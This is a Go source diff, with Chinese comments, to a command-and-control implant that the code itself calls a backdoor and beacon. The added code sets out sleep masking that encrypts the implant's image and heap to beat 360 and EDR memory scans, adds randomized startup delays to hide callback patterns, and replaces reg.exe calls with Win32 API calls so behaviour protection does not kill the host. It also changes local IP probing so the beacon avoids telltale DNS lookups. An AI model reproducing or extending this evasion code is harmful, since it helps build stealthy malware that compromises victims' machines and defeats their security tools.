@@ -8,7 +8,6 @@ import (
 	"fmt"
 	"net"
 	"os"
-	"os/exec"
 	"os/user"
 	"path/filepath"
 	"runtime"
@@ -30,6 +29,23 @@ type config struct {
 	SleepSeconds int `json:"sleep_seconds,omitempty"`
 	// JitterPercent 是心跳抖动百分比（0-90），缺省 20。
 	JitterPercent int `json:"jitter_percent,omitempty"`
+	// DisableSleepMask 关闭「睡眠混淆」（Windows x64 默认开启）。
+	//
+	// 睡眠期间把自身映像加密、醒来再解回，可对抗 360/EDR 的内存扫描；排障或
+	// 与不兼容环境联调时可用本开关（或环境变量 XT_NO_SLEEP_MASK=1）关闭。
+	DisableSleepMask bool `json:"disable_sleep_mask,omitempty"`
+	// SleepMaskHeap 是睡眠混淆的堆加密模式（Windows x64）：
+	//
+	//	auto（缺省）/ full / needles / off；也可用环境变量 XT_SLEEP_MASK_HEAP 覆盖。
+	//   - auto：私有内存总量 ≤64MB 时全堆加密，否则只加密敏感字符串所在页；
+	//   - full：强制全私有堆加密（独立 exe / 注入进程）；
+	//   - needles：只加密敏感字符串（PSK/C2 地址/主机名等）所在页；
+	//   - off：只加密映像节（第一轮行为）。
+	SleepMaskHeap string `json:"sleep_mask_heap,omitempty"`
+	// StartupDelaySeconds 是首次回连前的随机延迟基数（秒，缺省 2）。
+	//
+	// 打散「进程启动后立刻外联」的行为特征；实际延迟在 0.75x~1.25x 之间抖动。
+	StartupDelaySeconds int `json:"startup_delay_seconds,omitempty"`
 	// Remark 是随上线信息上报的初始备注。
 	Remark string `json:"remark,omitempty"`
 	// FileNode 是 0xA8 插件取件所需的文件节点信息。
@@ -294,7 +310,7 @@ func buildHostInfo(cfg *config) (tcpproto.HostInfo, error) {
 		OsVersion: osVersion(),
 		OsType:    osType(),
 		Cpu:       runtime.GOARCH,
-		LocalIP:   localIP(),
+		LocalIP:   localIP(cfg.ListenerAddr),
 		// RemoteIP 是**出口 IP**，由监听器按连接口径填写（直连登记节点看到的对端
 		// IP，横向叶子登记父级的出口 IP）。后门自报恒为 "none"——它无从知道自
 		// 己在链路上以哪个地址出现，这是平台内置后门的权威口径
@@ -418,18 +434,8 @@ func windowsMachineGUID() string {
 	return registryValue(`HKLM\SOFTWARE\Microsoft\Cryptography`, "MachineGuid")
 }
 
-// registryValue 读取 HKLM 下的一个字符串值（纯 ASCII 结果；读不到返回空串）。
-func registryValue(key, name string) string {
-	out, err := exec.Command("reg", "query", key, "/v", name).Output()
-	if err != nil {
-		return ""
-	}
-	fields := strings.Fields(string(out))
-	if len(fields) < 3 {
-		return ""
-	}
-	return strings.TrimSpace(fields[len(fields)-1])
-}
+// registryValue 的 Windows 实现见 registry_windows.go（纯 Win32 API，无子进程）。
+// 不用 reg.exe：360 等行为防护会因「powershell 拉 reg.exe」终止宿主进程。
 
 // osType 返回控制面使用的系统类型（windows / linux / darwin）。
 func osType() string { return runtime.GOOS }
@@ -486,8 +492,14 @@ const (
 // 与平台的一处**增强**：平台在域名解析失败时直接给「未知」，这里再用字面量地址
 // 探测一次。隔离网络里没有 DNS 是常态，只按平台口径写会让主机列表的主地址退化成
 // 主机标识前缀——操作员看不到这台机器的 IP。
-func localIP() string {
-	if ip := probeLocalIP(localIPProbe); ip != "" {
+func localIP(probe ...string) string {
+	first := localIPProbe
+	if len(probe) > 0 && strings.TrimSpace(probe[0]) != "" {
+		// 优先用监听器地址探测出口 IP：只让内核查一次路由表，不产生外部 DNS/报文，
+		// 避免 beacon 一上线就向公网域名发 DNS（行为防护的常见特征）。
+		first = probe[0]
+	}
+	if ip := probeLocalIP(first); ip != "" {
 		return ip
 	}
 	if ip := probeLocalIP(localIPFallbackProbe); ip != "" {
